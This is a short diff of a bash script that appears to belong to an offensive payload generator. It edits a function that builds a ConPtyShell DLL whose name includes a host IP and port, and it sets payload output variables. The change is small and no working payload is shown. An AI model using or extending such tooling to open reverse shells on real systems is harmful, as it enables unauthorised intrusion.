@@ -214,7 +214,7 @@ set_powershell_interactive_shell_memory() {
 
 
 build_conpty_dll() {
-    dotnet_command="build"
+    local dotnet_command="build"
     prepare_generic_windows_shell
     local target_conpty_dir="ConPtyShell_${host_ip}_${host_port}"    
     if [[ -d $target_conpty_dir ]]; then
@@ -236,7 +236,8 @@ build_conpty_dll() {
     fi
     unzip -qq -o $target_build_dir.zip
     dll_name="$target_build_dir/$target_conpty_dir.dll"
-
+    payload_output="$dll_name"
+    payload_file="$dll_name"
 }
 
 create_powershell_interactive_shell_memory() {
